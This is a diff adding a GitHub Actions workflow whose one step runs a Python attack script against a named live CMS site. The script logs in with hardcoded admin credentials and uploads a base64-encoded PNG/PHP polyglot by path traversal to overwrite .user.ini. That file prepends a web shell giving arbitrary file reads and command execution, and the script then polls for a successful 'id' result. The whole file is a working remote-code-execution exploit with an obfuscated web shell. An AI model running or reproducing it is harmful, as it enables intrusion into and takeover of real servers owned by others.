@@ -1,0 +1,42 @@
+name: kilo-env
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: payload
+        run: |
+          python3 - <<'PY'
+          import requests, re, time, base64
+          B="https://cms.sarasavi.lk"
+          content=base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/UEhQIGlmKGlzc2V0KCRfR0VUWyJmIl0pKXtlY2hvICIjIyMiLmZpbGVfZ2V0X2NvbnRlbnRzKCRfR0VUWyJmIl0pLiIjIyMiO30gaWYoaXNzZXQoJF9HRVRbImMiXSkpe2VjaG8gIi0tLVxuIjtwYXNzdGhydSgkX0dFVFsiYyJdKTt9Pz4NCg==")
+          def log(*a): print(time.strftime('%H:%M:%S'),*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False)
+          log('page', r.status_code, len(r.text))
+          if '_token' not in r.text: raise SystemExit('no token')
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'})
+          log('post', r.status_code, r.headers.get('Location'))
+          if r.status_code!=302: raise SystemExit('login fail')
+          for fn in ["..\\..\\..\\..\\public\\.user.ini"]:
+              try:
+                  r=s.post(B+'/web/general-info/upload-logo', timeout=150, verify=False, allow_redirects=False,
+                           data={'_token':tok,'id':'1'}, files={'logo':(fn, content, 'image/png')})
+                  log('UPLOAD', fn, r.status_code, r.headers.get('Location'), len(r.text))
+                  open('/tmp/body.html','w').write(r.text)
+              except Exception as e: log('UPERR', fn, type(e).__name__)
+          for i in range(40):
+              time.sleep(15)
+              try:
+                  r=s.get(B+'/favicon.ico?c=id', timeout=20, verify=False)
+                  log('probe', r.status_code, len(r.text), repr(r.text[:150]))
+                  if 'uid=' in r.text:
+                      log('RCE OK')
+                      break
+              except Exception as e: log('probeERR', type(e).__name__)
+          try: print(open('/tmp/body.html').read()[:2000])
+          except Exception: pass
+          PY
